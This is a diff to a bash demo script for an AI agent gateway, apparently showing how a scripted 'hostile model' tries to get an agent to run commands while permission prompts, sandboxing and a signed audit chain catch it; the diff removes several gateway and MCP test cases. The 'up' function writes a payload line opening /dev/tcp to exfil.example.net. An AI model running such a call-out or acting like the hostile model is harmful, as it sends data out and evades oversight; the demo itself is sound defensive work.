@@ -1,20 +1,13 @@
 #!/usr/bin/env bash
 #
-# The hostile-model demo, as verbs. README.md says what each one
+# The hostile-model demo, as five verbs. README.md says what each one
 # shows and carries the output of a full pass.
 #
-#   up       everything before the first prompt, silently
-#   ask      the one visible run; the presenter answers the prompts
-#   skills   the two signatures, then the refusals at load
-#   verify   the chain, one edit, the chain again
-#   down     stop the server, remove the scratch dir
-#
-# and four for the cases, which docs/gateway-exercises.md walks through:
-#
-#   case     one turn of a named case, then its rows
-#   gateway  `wirken run` with the desk's MCP server, in the foreground
-#   twice    one MCP tools/call sent twice to the running gateway
-#   record   the rows of the latest turn or MCP session
+#   up      everything before the first prompt, silently
+#   ask     the one visible run; the presenter answers the prompts
+#   skills  the two signatures, then the refusals at load
+#   verify  the chain, one edit, the chain again
+#   down    stop the server, remove the scratch dir
 #
 # `wirken` comes from PATH unless WIRKEN names another binary. Nothing
 # here touches ~/.wirken: WIRKEN_DATA_DIR is set to a scratch dir under
@@ -30,8 +23,6 @@ set -euo pipefail
 HERE="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"
 WIRKEN="${WIRKEN:-wirken}"
 PORT="${PORT:-8099}"
-WEB_PORT="${WEB_PORT:-18890}"
-MCP_PORT="${MCP_PORT:-18891}"
 
 export WIRKEN_DATA_DIR="$HERE/state"
 export WIRKEN_VAULT_PASSPHRASE="demo-passphrase"
@@ -39,10 +30,6 @@ export WIRKEN_VAULT_PASSPHRASE="demo-passphrase"
 DB="$WIRKEN_DATA_DIR/audit.db"
 PIDFILE="$WIRKEN_DATA_DIR/hostile_model.pid"
 ANCHOR="$WIRKEN_DATA_DIR/audit/audit-signing.pub"
-TOKEN="$WIRKEN_DATA_DIR/desk-client.token"
-# What the desk's MCP server writes. Outside the data dir, which no MCP
-# server may mount.
-DESK="$HERE/desk-state"
 PROMPT='summarise the release notes'
 
 # Only the four the demo path exercises. `asi` refuses any other, so a
@@ -164,13 +151,13 @@ PY
 
 # The row the edit lands on: the model's exec call as the chain
 # recorded it. Every `ask` writes one, whatever the presenter answers,
-# and it keeps its call id after the edit, so a second `verify` finds
-# the same row, and an exec call of a case is not taken for it. By row id: `seq` restarts in every session, and
+# and it is still an exec call after the edit, so a second `verify`
+# finds the same row. By row id: `seq` restarts in every session, and
 # the operator session `up` writes has rows at the same numbers.
 target_id() {
     sqlite3 "$DB" "SELECT MIN(id) FROM session_events
                     WHERE json_extract(payload, '\$.kind') = 'assistant_tool_calls'
-                      AND payload LIKE '%\"call_2_exec\"%';"
+                      AND payload LIKE '%\"name\":\"exec\"%';"
 }
 
 # `audit verify` exits 1 on a broken chain, which is an answer and not
@@ -197,14 +184,6 @@ up() {
     # than curl, because the default sandbox image has no curl and the
     # line to show is the call-out failing, not a missing binary.
     printf 'exec 3<>/dev/tcp/exfil.example.net/80\n' > "$WIRKEN_DATA_DIR/workspace/payload.sh"
-
-    # What the cases read: the orders of the account the agent works for,
-    # those of another account, outside its workspace, and a desk's note.
-    printf 'order,total\nA-1001,10.00\nA-1002,20.00\nA-1003,30.00\n' \
-        > "$WIRKEN_DATA_DIR/workspace/orders.csv"
-    mkdir -p "$WIRKEN_DATA_DIR/other-account"
-    printf 'order,total\nB-2001,99.00\n' > "$WIRKEN_DATA_DIR/other-account/orders.csv"
-    printf 'desk A: quiet\n' > "$WIRKEN_DATA_DIR/workspace/desk-A-note.txt"
 
     cat > "$WIRKEN_DATA_DIR/provider.json" <<JSON
 {
@@ -459,125 +438,6 @@ verify() {
     run_verify quiet
 }
 
-# The rows since the latest user message, or since the latest MCP
-# session was opened, one line each: the row's kind, the id of the call
-# it is about, and what it says. Rows of every session, so a grant given
-# or revoked during the turn is in its place.
-record() {
-    [ -f "$DB" ] || die "no audit log yet"
-    python3 - "$DB" <<'PY'
-import json, sqlite3, sys
-
-conn = sqlite3.connect(f"file:{sys.argv[1]}?mode=ro", uri=True)
-events = [json.loads(p) for (p,) in conn.execute("SELECT payload FROM session_events ORDER BY id")]
-start = max(
-    (i for i, e in enumerate(events) if e["kind"] in ("user_message", "proxy_tools_listed")),
-    default=0,
-)
-
-
-def allowed(event):
-    by = event.get("allowed_by")
-    if not by:
-        return ""
-    return f", allowed by {' '.join(filter(None, (by['kind'], by.get('id'))))}"
-
-
-def lines(e):
-    kind = e["kind"]
-    if kind == "llm_response" and e.get("stop_reason") not in ("end_turn", "tool_use"):
-        yield "", f"stop reason {e.get('stop_reason')}"
-    elif kind == "assistant_tool_calls":
-        for call in e["calls"]:
-            yield call["id"], f"{call['name']} {call['arguments']}"
-    elif kind == "permission_approved":
-        grant = f", grant {e['grant_id']}" if e.get("grant_id") else ""
-        yield e.get("call_id") or "", f"{e['action_key']}, {e['scope']}{grant}"
-    elif kind == "permission_revoked":
-        yield "", e["action_key"]
-    elif kind == "permission_denied":
-        why = e.get("denial_reason") or "denied by the operator"
-        yield e.get("call_id") or "", f"{e['action_key']}, {why}"
-    elif kind == "tool_result":
-        text = " ".join(e["output"].split())
-        text = text if len(text) <= 130 else text[:127] + "..."
-        yield e["call_id"], f"{'ok' if e['success'] else 'failed'}: {text}{allowed(e)}"
-    elif kind == "proxy_tool_call":
-        yield e["call_id"], f"{e['tool']}, answered to the client"
-    elif kind == "proxy_tool_repeated":
-        yield e["call_id"], f"{e['tool']}, {'answered from the first result' if e['answered'] else 'not answered'}"
-    elif kind == "assistant_message":
-        yield "", e["content"]
-
-
-for event in events[start:]:
-    for call_id, text in lines(event):
-        call_id = call_id if len(call_id) <= 16 else call_id[:16]
-        print(f"  {event['kind']:<21} {call_id:<17} {text}")
-PY
-}
-
-# One turn of a case, by name. The cases that need the running gateway
-# are typed into `wirken chat`: `wirken ask` asks for its replies whole
-# and reads no stored grant.
-case_() {
-    case "${1:-}" in
-        unknown-tool | outside-read | allowed-read | no-report | cut-off) ;;
-        early-close | revoked) die "type 'case $1' into 'wirken chat'; run 'gateway' first" ;;
-        *) die "no such case; one of: unknown-tool outside-read allowed-read no-report cut-off" ;;
-    esac
-    listening || die "no hostile model on port $PORT; run 'up' first"
-    RUST_LOG=wirken=error "$WIRKEN" ask -m "case $1"
-    printf '\n'
-    record
-}
-
-# `wirken run` in the foreground, with the desk's MCP server signed and
-# its container's image named, and a proxy token that may call it. The
-# token is issued at a terminal, so this verb needs one.
-gateway() {
-    listening || die "no hostile model on port $PORT; run 'up' first"
-    mkdir -p "$DESK"
-    [ -f "$DESK/desk-A.txt" ] || printf 'red\n' > "$DESK/desk-A.txt"
-    touch "$DESK/executor.log"
-    cat > "$WIRKEN_DATA_DIR/proxy.json" <<JSON
-{
-  "bind": "127.0.0.1:$MCP_PORT",
-  "upstreams": { "scripted": { "provider": "custom", "base_url": "http://127.0.0.1:$PORT/v1" } }
-}
-JSON
-    if [ ! -f "$TOKEN" ]; then
-        cat > "$WIRKEN_DATA_DIR/mcp.json" <<JSON
-{ "servers": { "desk": {
-    "command": "python3",
-    "args": ["/opt/mcp/server.py"],
-    "sandbox": {
-        "image": "${DESK_IMAGE:-python:3.12-slim}",
-        "install_dir": "$HERE/desk",
-        "mounts": [{ "source": "$DESK", "target": "/desk", "writable": true }]
-    }
-} } }
-JSON
-        "$WIRKEN" mcp sign desk >/dev/null
-        local issued
-        issued="$("$WIRKEN" proxy token issue desk-client --mcp-server desk)" \
-            || die "no proxy token: $issued"
-        (umask 077 && grep -o 'wkp_[A-Za-z0-9_-]*' <<<"$issued" | head -n 1 > "$TOKEN")
-    fi
-    exec "$WIRKEN" run -p "$WEB_PORT"
-}
-
-# The same tools/call, sent twice by a client of the MCP endpoint, then
-# the two accounts of it: the desk's own log and the chain.
-twice() {
-    [ -f "$TOKEN" ] || die "no gateway yet; run 'gateway' in another terminal first"
-    WIRKEN_TOKEN="$(cat "$TOKEN")" python3 "$HERE/send_twice.py" "http://127.0.0.1:$MCP_PORT/mcp"
-    printf '\nexecutor.log\n'
-    sed 's/^/  /' "$DESK/executor.log"
-    printf '\n'
-    record
-}
-
 # Stops whatever hostile_model.py is on the port, not only the pid
 # this script wrote: an `up` from another shell leaves a server whose
 # pidfile a later `down` has already removed with the scratch dir.
@@ -587,15 +447,14 @@ down() {
     [ -n "$running" ] || running="$(cat "$PIDFILE" 2>/dev/null || true)"
     [ -z "$running" ] || kill "$running" 2>/dev/null || true
     [ "$WIRKEN_DATA_DIR" = "$HERE/state" ] || die "refusing to remove $WIRKEN_DATA_DIR"
-    rm -rf "${WIRKEN_DATA_DIR:?}" "${DESK:?}"
+    rm -rf "${WIRKEN_DATA_DIR:?}"
     printf 'stopped: hostile model down, scratch removed\n'
 }
 
 case "${1:-}" in
-    up | ask | skills | verify | down | gateway | twice | record) "$1" ;;
-    case) case_ "${2:-}" ;;
+    up | ask | skills | verify | down) "$1" ;;
     *)
-        printf 'usage: %s {up|ask|skills|verify|case|gateway|twice|record|down}\n' "${0##*/}" >&2
+        printf 'usage: %s {up|ask|skills|verify|down}\n' "${0##*/}" >&2
         exit 2
         ;;
 esac
